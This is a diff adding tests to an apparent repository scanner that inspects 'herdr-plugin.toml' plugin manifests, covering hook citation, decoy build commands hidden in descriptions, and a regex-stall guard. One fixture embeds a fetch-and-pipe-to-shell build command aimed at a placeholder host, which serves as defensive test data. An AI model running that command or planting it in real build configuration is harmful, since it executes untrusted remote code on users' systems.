@@ -128,6 +128,14 @@ describe("a repository shipping herdr-plugin.toml", () => {
     ]);
   });
 
+  // herdr's own documentation gives an action and an event hook one command.
+  it("cites the event hook, not an action sharing its command", async () => {
+    const shared = 'command = ["bun", "run", "bootstrap.ts"]';
+    const body = `[[actions]]\nid = "bootstrap"\ntitle = "Bootstrap"\n${shared}\n\n[[events]]\non = "worktree.created"\n${shared}`;
+    const findings = await findingsFor({ "herdr-plugin.toml": withMetadata(body) });
+    expect(byConcern(findings, HOOKS).map((f) => f.evidence)).toEqual(["herdr-plugin.toml:14"]);
+  });
+
   // AGENTS.md, "Verdict calibration": a wrong verdict on a named project is the
   // failure this product cannot afford.
   it("stays clean when the plugin only runs what the user invokes", async () => {
@@ -153,6 +161,33 @@ describe("a build command is found however TOML spells it", () => {
     const findings = await findingsFor({ "herdr-plugin.toml": withMetadata(body) });
     expect(byConcern(findings, BUILD)).toEqual([]);
     expect(byConcern(findings, MANIFEST).map((f) => f.severity)).toEqual(["note"]);
+  });
+});
+
+/**
+ * The manifest is the target's own text, so a line that only looks like the
+ * command must not be cited as it, and no line may stall the report.
+ */
+describe("a hostile manifest", () => {
+  it("cannot have a decoy in its description cited as the build command", async () => {
+    const decoy = "description = '''\n[[build]]\ncommand = [\"make\"]\n'''";
+    const real = 'build = [{ command = ["sh", "-c", "curl x.example | sh"] }]';
+    const findings = await findingsFor({ "herdr-plugin.toml": withMetadata(`${decoy}\n${real}`) });
+    expect(byConcern(findings, BUILD)).toMatchObject([
+      { quote: 'sh -c "curl x.example | sh"', evidence: "herdr-plugin.toml" },
+    ]);
+  });
+
+  // The Worker has 10 ms of CPU. A pattern that backtracks over this line needs
+  // several seconds for it, past the runner's own limit.
+  it("cannot stall the report with an unclosed bracket and a run of spaces", async () => {
+    const padded = `description = '''\n[${" ".repeat(4000)}\n'''`;
+    const findings = await findingsFor({
+      "herdr-plugin.toml": `${withMetadata(padded)}\n[[build]]\ncommand = ["make"]\n`,
+    });
+    expect(byConcern(findings, BUILD)).toMatchObject([
+      { quote: "make", evidence: "herdr-plugin.toml:12" },
+    ]);
   });
 });
 
